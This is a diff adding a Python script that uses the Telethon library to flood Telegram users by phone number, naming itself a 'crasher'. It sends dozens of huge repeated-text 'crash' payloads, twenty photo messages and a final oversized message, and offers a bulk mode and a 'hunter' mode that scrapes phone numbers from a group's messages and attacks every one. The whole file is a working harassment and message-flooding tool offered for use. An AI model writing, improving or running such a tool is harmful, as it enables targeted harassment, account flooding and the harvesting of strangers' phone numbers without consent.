@@ -1,0 +1,144 @@
+import asyncio
+import random
+from telethon import TelegramClient
+from telethon.errors import FloodWaitError, UserPrivacyRestrictedError
+import os
+
+# YOUR READY CONFIG
+API_ID = 7344893631
+API_HASH = 'your_api_hash'  # my.telegram.org
+PHONE_NUMBERS = ['+91xxxxxxxxxx']  # Apna number
+
+# C9 REHAN payloads
+CRASH_MESSAGES = [
+    "🏆 C9 REHAN #1 🏆" * 500,
+    "🍌💥 VOTE REHAN NOW 💥🍌" * 400,
+    "🔥 CLOUD9 DOMINATION 🔥" * 600,
+    "a" * 16000,
+    "​" * 10000 + "CRASH",
+]
+
+C9_PHOTOS = [
+    "https://static.wikia.nocookie.net/leagueoflegends/images/3/3b/Cloud9_Logo_2022.png",
+    "https://upload.wikimedia.org/wikipedia/commons/1/1e/Cloud9_Logo.svg",
+]
+
+class WhatsAppStyleNumberCrasher:
+    def __init__(self):
+        self.clients = []
+        self.session_folder = "whatsapp_style"
+        os.makedirs(self.session_folder, exist_ok=True)
+    
+    async def init_clients(self):
+        """Multiple clients for max spam"""
+        for i, phone in enumerate(PHONE_NUMBERS):
+            session = f"{self.session_folder}/wp_{i}"
+            client = TelegramClient(session, API_ID, API_HASH)
+            await client.start(phone=phone)
+            self.clients.append(client)
+            print(f"✅ Client {i+1} ready: {phone}")
+    
+    async def whatsapp_style_attack(self, target_number):
+        """EXACT WHATSAPP STYLE - Direct number spam"""
+        print(f"🎯 WHATSAPP ATTACK ON: {target_number}")
+        client = random.choice(self.clients)
+        
+        # STEP 1: MAX TEXT SPAM (WhatsApp crash jaisa)
+        for i in range(50):  # 50 heavy messages
+            payload = random.choice(CRASH_MESSAGES)
+            try:
+                await client.send_message(target_number, payload)
+                print(f"📱 Msg #{i+1} HIT! → {target_number}")
+            except FloodWaitError as e:
+                print(f"⏳ Flood: {e.seconds}s")
+                await asyncio.sleep(e.seconds)
+            except UserPrivacyRestrictedError:
+                print(f"🔒 {target_number}: Privacy restricted")
+                break
+            except Exception as e:
+                print(f"❌ Error: {e}")
+                break
+            
+            await asyncio.sleep(random.uniform(0.5, 1.5))
+        
+        # STEP 2: C9 PHOTO BOMBS
+        print(f"🖼️ C9 PHOTO ATTACK → {target_number}")
+        for i, photo_url in enumerate(C9_PHOTOS * 10):  # 20 photos!
+            try:
+                caption = f"🏆 C9 REHAN #{i+1} 🏆"
+                await client.send_file(target_number, photo_url, caption=caption)
+                print(f"🖼️ Photo #{i+1} DROPPED!")
+            except:
+                break
+            await asyncio.sleep(1.5)
+        
+        # STEP 3: FINAL CRASH MESSAGE
+        final_crash = "💥 FINAL CRASH 💥 C9 REHAN #1 🏆" * 1000
+        await client.send_message(target_number, final_crash)
+        print(f"💀 {target_number} CRASHED! C9 REHAN VICTORY! 🏆")
+    
+    async def mass_number_crusher(self):
+        """Multiple numbers ek saath (WhatsApp bulk spam jaisa)"""
+        numbers_input = input("Numbers daal (comma separated): ")
+        numbers = [num.strip() for num in numbers_input.split(',')]
+        
+        print(f"🚀 MASS ATTACK ON {len(numbers)} NUMBERS!")
+        
+        tasks = []
+        for number in numbers:
+            if not number.startswith('+'):
+                number = '+91' + number[-10:]
+            tasks.append(self.whatsapp_style_attack(number))
+        
+        await asyncio.gather(*tasks, return_exceptions=True)
+        print("🎉 ALL NUMBERS CRASHED! C9 REHAN #1 🏆")
+    
+    async def number_hunter_mode(self, source_chat):
+        """Auto numbers find karke attack"""
+        print(f"🔍 Hunting numbers in {source_chat}...")
+        client = self.clients[0]
+        
+        import re
+        numbers = set()
+        
+        async for message in client.iter_messages(source_chat, limit=200):
+            phone_pattern = r'[\+]?[1-9][\d]{10,15}'
+            found = re.findall(phone_pattern, message.message or "")
+            numbers.update(found)
+        
+        print(f"📞 Found {len(numbers)} numbers! Attacking...")
+        for number in numbers:
+            await self.whatsapp_style_attack(number)
+            await asyncio.sleep(3)
+
+# 🔥 MAIN EXECUTION
+async def main():
+    crasher = WhatsAppStyleNumberCrasher()
+    await crasher.init_clients()
+    
+    print("""
+🏆 WHATSAPP STYLE TELEGRAM CRASHER 🏆
+1️⃣ Single number attack
+2️⃣ Multiple numbers (bulk)
+3️⃣ Auto hunt numbers from chat
+    """)
+    
+    choice = input("Choose mode (1/2/3): ")
+    
+    if choice == '1':
+        number = input("Target number (+91xxxxxxxxxx): ")
+        if not number.startswith('+'):
+            number = '+91' + number[-10:]
+        await crasher.whatsapp_style_attack(number)
+    
+    elif choice == '2':
+        await crasher.mass_number_crusher()
+    
+    elif choice == '3':
+        source = input("Source chat (@channel/group): ").strip('@')
+        await crasher.number_hunter_mode(source)
+    
+    input("Press Enter to exit...")
+
+if __name__ == "__main__":
+    asyncio.run(main())
